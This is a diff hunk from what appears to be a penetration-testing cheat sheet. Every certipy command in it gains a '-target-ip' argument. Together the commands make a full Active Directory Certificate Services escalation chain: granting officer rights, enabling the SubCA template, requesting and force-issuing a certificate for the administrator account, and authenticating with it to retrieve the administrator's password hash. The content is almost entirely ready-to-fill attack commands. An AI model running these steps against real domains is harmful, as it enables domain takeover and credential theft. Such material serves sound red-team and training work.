@@ -414,23 +414,23 @@ certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {
 # -upn (name of the account in e-mail format, e.g: adminstrator@domain.local)
 
 # add a new officer (grant the user the 'Manage Certificates' rights)
-certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -dc-ip "{{RHOST}}" -ca '{{CA-NAME}}' -add-officer '{{USERNAME}}'
+certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -dc-ip "{{RHOST}}" -target-ip "{{RHOST}}" -ca '{{CA-NAME}}' -add-officer '{{USERNAME}}'
 
 # OPTIONAL
 # display enabled certificate template
-certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -dc-ip "{{RHOST}}" -ca '{{CA-NAME}}' -list-templates
+certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -dc-ip "{{RHOST}}" -target-ip "{{RHOST}}" -ca '{{CA-NAME}}' -list-templates
 
 # Enable SubCa certificate template
-certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -dc-ip "{{RHOST}}" -ca '{{CA-NAME}}' -enable-template 'SubCA'
+certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -dc-ip "{{RHOST}}" -target-ip "{{RHOST}}" -ca '{{CA-NAME}}' -enable-template 'SubCA'
 
 # issue a request (This will fail, save the key)
-certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -ca '{{CA-NAME}}' -template SubCA -upn administrator@{{DOMAIN}}.{{ROOTDNS}} -dc-ip "{{RHOST}}"
+certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -target-ip "{{RHOST}}" -ca '{{CA-NAME}}' -template SubCA -upn administrator@{{DOMAIN}}.{{ROOTDNS}} -dc-ip "{{RHOST}}"
 
 # verify the issues request
-certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}'  -ca '{{CA-NAME}}' -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -issue-request <ticket_id> -dc-ip "{{RHOST}}"
+certipy ca -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}'  -ca '{{CA-NAME}}' -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -target-ip "{{RHOST}}" -issue-request <ticket_id> -dc-ip "{{RHOST}}"
 
 # retrieve the issued request
-certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -ca '{{CA-NAME}}' -dc-ip "{{RHOST}}" -template SubCA -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -upn administrator@{{DOMAIN}}.{{ROOTDNS}} -retrieve <ticket_id>
+certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -ca '{{CA-NAME}}' -dc-ip "{{RHOST}}" -template SubCA -target '{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -target-ip "{{RHOST}}" -upn administrator@{{DOMAIN}}.{{ROOTDNS}} -retrieve <ticket_id>
 
 # authenticate using the administrator.pfx file, this will retrieve the administrator hash
 certipy auth -pfx administrator.pfx
